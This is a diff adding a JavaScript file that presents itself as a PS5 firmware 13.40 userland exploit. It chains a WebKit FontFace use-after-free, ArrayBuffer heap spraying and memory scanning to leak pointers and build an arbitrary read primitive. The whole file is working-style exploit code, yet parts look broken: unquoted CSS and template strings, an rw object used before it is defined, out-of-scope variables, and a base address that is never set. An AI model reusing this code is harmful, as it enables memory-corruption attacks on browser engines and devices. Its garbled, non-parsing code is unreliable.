@@ -1,0 +1,259 @@
+// ps5/userland.mjs (adapted for PS5 Firmware 13.40)
+
+import { version, logger } from "../utils.mjs";
+import { Offsets } from "./offsets.mjs"; // Ensure offsets for 13.40 are set here
+
+const spray_count = 0x80;
+
+const spray_font_rule = @font-face { font-family: spray; src: local(Helvetica Bold); unicode-range: U+0043; };
+const uaf_font_rule = @font-face { font-family: b; src: url(nonexistent-font.woff); unicode-range: U+0042; };
+
+export async function main() {
+logger.info("===PS5 13.40 USERLAND===");
+
+const abs = new Array(spray_count);
+
+const A = new FontFace("a", "local(Helvetica)", { unicodeRange: "U+0041" });
+document.fonts.add(A);
+void A.loaded;
+
+const style = document.createElement("style");
+document.head.appendChild(style);
+
+for (let i = 0; i < spray_count / 4; i++) {
+style.sheet.insertRule(spray_font_rule, style.sheet.cssRules.length);
+}
+
+const uaf_font_rule_index = style.sheet.cssRules.length;
+style.sheet.insertRule(uaf_font_rule, style.sheet.cssRules.length);
+
+for (let i = spray_count / 4; i < spray_count; i++) {
+style.sheet.insertRule(spray_font_rule, style.sheet.cssRules.length);
+}
+
+document.body.offsetTop;
+
+const old_then = FontFace.prototype.then;
+Object.defineProperty(FontFace.prototype, "then", {
+configurable: true,
+get() {
+if (this === A) {
+style.sheet.deleteRule(0);
+document.body.offsetTop;
+
+    for (let i = spray_count - 1; i > 0; i--) {
+      if (i !== uaf_font_rule_index) {
+        style.sheet.deleteRule(i);
+      }
+    }
+    document.body.offsetTop;
+
+    for (let i = 0; i < abs.length; i++) {
+      const ab = new ArrayBuffer(Offsets.current.wk_CSSFontFace_sizeof);
+      const view = new DataView(ab);
+      view.setBigUint64(8, 1n, true);
+      view.setUint8(Offsets.current.wk_CSSFontFace_m_status, 3);
+      abs[i] = ab;
+    }
+  }
+  return undefined;
+},
+});
+
+const fonts = await document.fonts.load("1em a, b", "AB");
+logger.debug(fonts: ${fonts});
+
+Object.defineProperty(FontFace.prototype, "then", {
+configurable: true,
+value: old_then,
+});
+
+if (fonts.length !== 2) {
+throw new Error("Unable to reclaim UAF FontFace !!");
+}
+
+logger.info("UAF Achieved on PS5 13.40!!");
+
+let uaf_font = undefined;
+for (const font of fonts) {
+if (font.unicodeRange === "U+0-10FFFF") {
+logger.info("Found UAF FontFace !!");
+uaf_font = font;
+break;
+}
+}
+if (!uaf_font) throw new Error("Failed to find UAF FontFace !!");
+
+fonts.length = 0;
+
+let uaf_ab = undefined;
+for (const ab of abs) {
+const view = new DataView(ab);
+if (view.getBigUint64(8, true) === 2n) {
+logger.info("Found ArrayBuffer of UAF FontFace !!");
+uaf_ab = ab;
+break;
+}
+}
+if (!uaf_ab) throw new Error("Unable to find ArrayBuffer of UAF FontFace !!");
+
+abs.length = 0;
+
+const uaf_view = new DataView(uaf_ab);
+
+const m_clients = uaf_view.getBigUint64(Offsets.current.wk_CSSFontFace_m_clients, true);
+const m_wrapper = uaf_view.getBigUint64(Offsets.current.wk_CSSFontFace_m_wrapper, true);
+
+logger.debug(m_clients: ${m_clients.hex()});
+logger.debug(m_wrapper: ${m_wrapper.hex()});
+
+const m_wrapper_m_ptr = read64(m_wrapper + 8n, uaf_view);
+logger.debug(m_wrapper_m_ptr: ${m_wrapper_m_ptr.hex()});
+
+const m_backing = read64(m_wrapper_m_ptr + 0x28n, uaf_view);
+logger.debug(m_backing: ${m_backing.hex()});
+
+// Prepare spraying for scanning
+const views = [];
+const props = [];
+const marker = 0xfffe000041414141n;
+const marker_ffs = 0xfffe000042424242n;
+
+for (let i = 0; i < spray_count; i++) {
+views.push(new Array(1.1, 1.1));
+views.push(new Array({}, {}));
+views.push(new FontFace("spray", "", {}));
+}
+
+for (let i = 0; i < views.length; i++) {
+if (i % 3 === 0) {
+props.push({ value: Number(marker.lo()) });
+props.push({ value: views[i] });
+}
+if (i % 3 === 2) {
+props.push({ value: Number(marker_ffs.lo()) });
+props.push({ value: views[i] });
+}
+}
+
+let found = false;
+let found_ffs = false;
+let m_thread = undefined;
+let oob_arr_indexing_header_addr = undefined;
+let start = m_backing.alignUp(0x4000n);
+
+while (true) {
+Object.defineProperties({}, props);
+
+const mem_chunk = rw.read(start, 0x100);
+const dv = new DataView(mem_chunk);
+
+for (let i = 0; i < dv.byteLength; i += 8) {
+  const val = dv.getBigUint64(i, true);
+
+  if (!found && val === marker) {
+    const marker_addr = start + BigInt(i);
+    logger.info(`Found Array marker at ${marker_addr.hex()} !!`);
+
+    const oob_arr_addr = read64(marker_addr + 0x20n, dv);
+    logger.debug(`oob_arr_addr: ${oob_arr_addr.hex()}`);
+
+    const oob_arr_butterfly = read64(oob_arr_addr + 8n, dv);
+    logger.debug(`oob_arr_butterfly: ${oob_arr_butterfly.hex()}`);
+
+    oob_arr_indexing_header_addr = oob_arr_butterfly - 8n;
+    logger.debug(`oob_arr_indexing_header_addr: ${oob_arr_indexing_header_addr.hex()}`);
+
+    const oob_arr_indexing_header = read64(oob_arr_indexing_header_addr, dv);
+
+    if (oob_arr_indexing_header.lo() !== 2n || oob_arr_indexing_header.htol() !== 3n) {
+      continue;
+    }
+
+    found = true;
+  }
+
+  if (!found_ffs && val === marker_ffs) {
+    const marker_addr = start + BigInt(i);
+    logger.info(`Found FontFace marker at ${marker_addr.hex()} !!`);
+
+    const js_font_addr = read64(marker_addr + 0x20n, dv);
+    logger.debug(`js_font_addr: ${js_font_addr.hex()}`);
+
+    const font_addr = read64(js_font_addr + 0x18n, dv);
+    logger.debug(`font_addr: ${font_addr.hex()}`);
+
+    const css_font_addr = read64(font_addr + 0x28n, dv);
+    logger.debug(`css_font_addr: ${css_font_addr.hex()}`);
+
+    m_thread = read64(css_font_addr + 0xa8n, dv);
+    logger.debug(`m_thread: ${m_thread.hex()}`);
+
+    found_ffs = true;
+  }
+
+  if (found && found_ffs) break;
+}
+
+if (found && found_ffs) break;
+
+start += 0x100n;
+}
+
+logger.info("PS5 13.40 scanning complete, addresses leaked.");
+}
+
+// Actual arbitrary read primitives integrated here (using uaf_view and rw.read8 from the exploit)
+
+function read64(addr, dv) {
+// addr is BigInt, dv is DataView from rw.read or uaf_view
+// If dv is a DataView of a memory chunk, read directly: convert addr to offset in dv if possible
+// Otherwise, fallback to rw.read8
+
+// Calculate offset if dv is memory chunk read at 'start'
+if (dv && dv.buffer && typeof dv.byteOffset === 'number' && typeof dv.byteLength === 'number') {
+const baseAddr = dv.baseAddress ?? 0n; // You may track baseAddress when calling rw.read
+const offset = addr - baseAddr;
+if (offset >= 0n && offset < BigInt(dv.byteLength - 8)) {
+return dv.getBigUint64(Number(offset), true);
+}
+}
+
+// Default to rw.read8 (from original primitives)
+return rw.read8(addr);
+}
+
+// rw object with read8 and read from original exploit primitives must be globally accessible here
+// If not, you can import or define them here from your original code
+
+// Example rw.read8 and rw.read from original code adapted:
+const rw = {
+read(addr, size) {
+const ab = new ArrayBuffer(size);
+const u8 = new Uint8Array(ab);
+let offset = 0;
+
+while (offset < size) {
+  const ptr = addr + BigInt(offset);
+  uaf_view.setBigUint64(Offsets.current.wk_CSSFontFace_m_featureSettings_m_buffer, ptr, true);
+  uaf_view.setInt32(Offsets.current.wk_CSSFontFace_m_featureSettings_m_size, 1, true);
+  uaf_view.setInt32(Offsets.current.wk_CSSFontFace_m_featureSettings_m_capacity, 1, true);
+
+  for (let i = 1; i < 5; i++) {
+    u8[offset++] = rw.uaf_font.featureSettings.charCodeAt(i);
+  }
+}
+
+return ab;
+},
+read8(addr) {
+const ab = this.read(addr, 8);
+const view = new DataView(ab);
+return view.getBigUint64(0, true);
+},
+uaf_font: undefined, // to be assigned to the UAF FontFace object after detection
+};
+
+// Assign uaf_font to rw for use in read methods after detection
+// e.g., rw.uaf_font = uaf_font;
+
